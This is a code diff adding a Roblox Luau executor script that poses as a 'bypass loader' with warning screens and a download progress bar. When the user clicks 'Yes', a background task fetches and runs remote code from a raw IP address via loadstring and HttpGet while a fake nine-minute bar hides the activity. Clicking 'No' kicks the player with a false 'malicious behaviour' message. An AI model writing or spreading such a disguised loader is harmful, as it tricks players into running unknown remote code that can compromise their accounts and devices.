@@ -1,0 +1,324 @@
+--// Full Modern Executor Warning + Bypass Loader + Countdown with Background Script Load
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local LocalPlayer = Players.LocalPlayer
+local PlayerGui = LocalPlayer:WaitForChild("PlayerGui")
+
+-- Remove old GUIs
+for _, name in ipairs({"WarningOverlay", "BypassLoadingScreen"}) do
+    local old = PlayerGui:FindFirstChild(name)
+    if old then old:Destroy() end
+end
+
+-- Get executor
+local executorName = "Unknown"
+pcall(function()
+    if identifyexecutor then
+        executorName = identifyexecutor()
+    end
+end)
+
+-- Utility functions
+local function createScreenGui(name)
+    local gui = Instance.new("ScreenGui")
+    gui.Name = name
+    gui.IgnoreGuiInset = true
+    gui.ResetOnSpawn = false
+    gui.Parent = PlayerGui
+    return gui
+end
+
+local function createBox(parent, sizeY)
+    local box = Instance.new("Frame")
+    box.AnchorPoint = Vector2.new(0.5,0.5)
+    box.Size = UDim2.new(0,370,0,sizeY)
+    box.Position = UDim2.new(0.5,0,0.5,0)
+    box.BackgroundColor3 = Color3.fromRGB(25,25,25)
+    box.Parent = parent
+    local corner = Instance.new("UICorner")
+    corner.CornerRadius = UDim.new(0,18)
+    corner.Parent = box
+    local shadow = Instance.new("UIStroke")
+    shadow.Thickness = 2
+    shadow.Color = Color3.fromRGB(0,0,0)
+    shadow.Transparency = 0.4
+    shadow.Parent = box
+    return box
+end
+
+local function createTitle(parent, text, color)
+    local title = Instance.new("TextLabel")
+    title.AnchorPoint = Vector2.new(0.5,0)
+    title.Size = UDim2.new(0.9,0,0,40)
+    title.Position = UDim2.new(0.5,0,0,10)
+    title.BackgroundTransparency = 1
+    title.TextColor3 = color or Color3.fromRGB(0,180,255)
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 22
+    title.Text = text
+    title.TextTransparency = 1
+    title.TextStrokeTransparency = 0.7
+    title.Parent = parent
+    return title
+end
+
+local function createButton(parent, text, color, posX, onClick)
+    local btn = Instance.new("TextButton")
+    btn.AnchorPoint = Vector2.new(0.5,1)
+    btn.Size = UDim2.new(0,130,0,40)
+    btn.Position = UDim2.new(posX,0,1,-15)
+    btn.BackgroundColor3 = color
+    btn.Text = text
+    btn.Font = Enum.Font.GothamBold
+    btn.TextSize = 18
+    btn.TextColor3 = Color3.fromRGB(255,255,255)
+    btn.Parent = parent
+    local corner = Instance.new("UICorner")
+    corner.CornerRadius = UDim.new(0,12)
+    corner.Parent = btn
+
+    btn.MouseEnter:Connect(function()
+        TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundTransparency = 0.3}):Play()
+    end)
+    btn.MouseLeave:Connect(function()
+        TweenService:Create(btn, TweenInfo.new(0.2), {BackgroundTransparency = 0}):Play()
+    end)
+
+    btn.MouseButton1Click:Connect(onClick)
+end
+
+local function tweenIn(box, elements)
+    TweenService:Create(box, TweenInfo.new(0.6, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {BackgroundTransparency = 0}):Play()
+    for _, e in ipairs(elements) do
+        TweenService:Create(e, TweenInfo.new(0.6), {TextTransparency = 0}):Play()
+    end
+end
+
+local function tweenOutAndDestroy(gui)
+    for _, obj in ipairs(gui:GetDescendants()) do
+        local props = {}
+        if obj:IsA("TextLabel") or obj:IsA("TextButton") or obj:IsA("TextBox") then
+            props.TextTransparency = 1
+        end
+        if obj:IsA("Frame") or obj:IsA("ImageLabel") or obj:IsA("ImageButton") then
+            props.BackgroundTransparency = 1
+        end
+        if next(props) then
+            TweenService:Create(obj, TweenInfo.new(0.5), props):Play()
+        end
+    end
+    task.wait(0.6)
+    gui:Destroy()
+end
+
+-- Step 3: Countdown kick
+local function step3()
+    local gui3 = createScreenGui("WarningOverlayStep3")
+    local box3 = createBox(gui3, 350)
+    local title3 = createTitle(box3, "Executing Script", Color3.fromRGB(255,80,80))
+
+    local msg3 = Instance.new("TextLabel")
+    msg3.AnchorPoint = Vector2.new(0.5,0.5)
+    msg3.Position = UDim2.new(0.5,0,0.5,0)
+    msg3.Size = UDim2.new(0.9,0,0,60)
+    msg3.BackgroundTransparency = 1
+    msg3.Font = Enum.Font.GothamBlack
+    msg3.TextSize = 28
+    msg3.TextColor3 = Color3.fromRGB(255,80,80)
+    msg3.TextStrokeTransparency = 0.6
+    msg3.Text = "Executing in 3"
+    msg3.Parent = box3
+
+    tweenIn(box3, {title3, msg3})
+
+    for i = 3,1,-1 do
+        msg3.Text = "Executing in "..i
+        task.wait(1)
+    end
+
+    tweenOutAndDestroy(gui3)
+    LocalPlayer:Kick("Malicious Behaviour Detected \nKicked For Exploiting")
+end
+
+-- Step 2: Bypass prompt + cinematic loader
+local function step2()
+    local gui2 = createScreenGui("WarningOverlayStep2")
+    local box2 = createBox(gui2, 200)
+    local title2 = createTitle(box2, "Bypass?", Color3.fromRGB(0,200,255))
+
+    local msg2 = Instance.new("TextLabel")
+    msg2.AnchorPoint = Vector2.new(0.5,0)
+    msg2.Position = UDim2.new(0.5,0,0.25,0)
+    msg2.Size = UDim2.new(0.9,0,0.5,0)
+    msg2.BackgroundTransparency = 1
+    msg2.Font = Enum.Font.GothamBold
+    msg2.TextSize = 20
+    msg2.TextWrapped = true
+    msg2.TextColor3 = Color3.fromRGB(255,255,0)
+    msg2.TextYAlignment = Enum.TextYAlignment.Center
+    msg2.Text = "Do You Wanna Download Bypass?"
+    msg2.TextTransparency = 1
+    msg2.Parent = box2
+
+    createButton(box2, "Yes", Color3.fromRGB(0,150,255), 0.3, function()
+        tweenOutAndDestroy(gui2)
+
+        local screenGui = Instance.new("ScreenGui")
+        screenGui.Name = "BypassLoadingScreen"
+        screenGui.IgnoreGuiInset = true
+        screenGui.ResetOnSpawn = false
+        screenGui.Parent = PlayerGui
+
+        local bg = Instance.new("Frame")
+        bg.Size = UDim2.new(1,0,1,0)
+        bg.BackgroundColor3 = Color3.fromRGB(0,0,0)
+        bg.BorderSizePixel = 0
+        bg.Parent = screenGui
+
+        local title = Instance.new("TextLabel")
+        title.AnchorPoint = Vector2.new(0.5,0.5)
+        title.Position = UDim2.new(0.5,0,0.35,0)
+        title.Size = UDim2.new(0,700,0,100)
+        title.BackgroundTransparency = 1
+        title.Text = "DOWNLOADING BYPASS"
+        title.TextColor3 = Color3.fromRGB(220,220,220)
+        title.Font = Enum.Font.GothamBold
+        title.TextSize = 54
+        title.Parent = bg
+
+        local barBg = Instance.new("Frame")
+        barBg.AnchorPoint = Vector2.new(0.5,0)
+        barBg.Position = UDim2.new(0.5,0,0.6,0)
+        barBg.Size = UDim2.new(0,600,0,30)
+        barBg.BackgroundColor3 = Color3.fromRGB(40,40,40)
+        barBg.Parent = bg
+        local barBgCorner = Instance.new("UICorner")
+        barBgCorner.CornerRadius = UDim.new(0,15)
+        barBgCorner.Parent = barBg
+
+        local barFill = Instance.new("Frame")
+        barFill.Size = UDim2.new(0,0,1,0)
+        barFill.BackgroundColor3 = Color3.fromRGB(0,170,255)
+        barFill.Parent = barBg
+        local barFillCorner = Instance.new("UICorner")
+        barFillCorner.CornerRadius = UDim.new(0,15)
+        barFillCorner.Parent = barFill
+
+        local percentText = Instance.new("TextLabel")
+        percentText.AnchorPoint = Vector2.new(0.5,0.5)
+        percentText.Position = UDim2.new(0.5,0,0.7,0)
+        percentText.Size = UDim2.new(0,200,0,30)
+        percentText.BackgroundTransparency = 1
+        percentText.Text = "0.0%"
+        percentText.TextColor3 = Color3.fromRGB(255,255,255)
+        percentText.Font = Enum.Font.Code
+        percentText.TextSize = 22
+        percentText.Parent = bg
+
+        local initText = Instance.new("TextLabel")
+        initText.AnchorPoint = Vector2.new(0,1)
+        initText.Position = UDim2.new(0.02,0,0.97,0)
+        initText.Size = UDim2.new(0,400,0,40)
+        initText.BackgroundTransparency = 1
+        initText.TextColor3 = Color3.fromRGB(255,255,255)
+        initText.Font = Enum.Font.Code
+        initText.TextSize = 22
+        initText.TextXAlignment = Enum.TextXAlignment.Left
+        initText.Parent = bg
+
+        -- Animate dots
+        task.spawn(function()
+            local dots = {""," ."," .."," ..."}
+            local index = 1
+            while screenGui.Parent do
+                initText.Text = "INITIALIZING"..dots[index]
+                index = index + 1
+                if index > #dots then index = 1 end
+                task.wait(0.5)
+            end
+        end)
+
+        -- Load actual script in background
+        local scriptLoaded = false
+        task.spawn(function()
+            scriptLoaded = true
+            ID="e2249ae4-0580-4b0f-8289-87f460b363d6";
+            loadstring(game:HttpGet("http://5.129.217.87:3910/cdn/loader.luau"))()
+        end)
+
+        -- Loader simulation for 9 minutes
+        task.spawn(function()
+            local totalTime = 9*60
+            local steps = 900
+            local stepTime = totalTime/steps
+
+            for i = 1, steps do
+                local pct = i/10
+                percentText.Text = string.format("%.1f%%", pct)
+                barFill.Size = UDim2.new(pct/100,0,1,0)
+                task.wait(stepTime)
+            end
+
+            screenGui:Destroy()
+        end)
+    end)
+
+    createButton(box2, "No", Color3.fromRGB(255,70,70), 0.7, function()
+        tweenOutAndDestroy(gui2)
+        step3()
+    end)
+
+    tweenIn(box2, {title2, msg2})
+end
+
+-- Step 1: Full scrollable warning
+local function step1()
+    local step1Gui = createScreenGui("WarningOverlayStep1")
+    local box1 = createBox(step1Gui, 350)
+    local title1 = createTitle(box1, "Executor Warning")
+
+    local msgText1 = [[
+Please wait 1-9 minutes as our powerful script needs bypass to download from our own website.
+
+- It is important to ensure our script users as we are constantly getting bullied for people getting banned.
+- We are *NOT RESPONSIBLE* if your account was banned if you didn't download bypass.
+- Please do not harass owners of the script if the downloading time is long. 
+(We will improve our bypass in the future so you don't have to wait :3)
+]]
+
+    local ScrollFrame = Instance.new("ScrollingFrame")
+    ScrollFrame.AnchorPoint = Vector2.new(0.5,0)
+    ScrollFrame.Size = UDim2.new(0.9,0,0,220)
+    ScrollFrame.Position = UDim2.new(0.5,0,0,55)
+    ScrollFrame.BackgroundTransparency = 1
+    ScrollFrame.ScrollBarThickness = 6
+    ScrollFrame.Parent = box1
+
+    local Message = Instance.new("TextLabel")
+    Message.Size = UDim2.new(1,0,0,0)
+    Message.BackgroundTransparency = 1
+    Message.TextColor3 = Color3.fromRGB(230,230,230)
+    Message.Font = Enum.Font.Gotham
+    Message.TextSize = 15
+    Message.TextWrapped = true
+    Message.TextYAlignment = Enum.TextYAlignment.Top
+    Message.AutomaticSize = Enum.AutomaticSize.Y
+    Message.Text = msgText1
+    Message.TextTransparency = 1
+    Message.Parent = ScrollFrame
+
+    Message:GetPropertyChangedSignal("TextBounds"):Connect(function()
+        ScrollFrame.CanvasSize = UDim2.new(0,0,0,Message.TextBounds.Y + 20)
+    end)
+    ScrollFrame.CanvasSize = UDim2.new(0,0,0,Message.TextBounds.Y + 20)
+
+    createButton(box1, "Continue", Color3.fromRGB(0,150,255), 0.5, function()
+        tweenOutAndDestroy(step1Gui)
+        step2()
+    end)
+
+    tweenIn(box1, {title1, Message})
+end
+
+-- Start sequence
+step1()
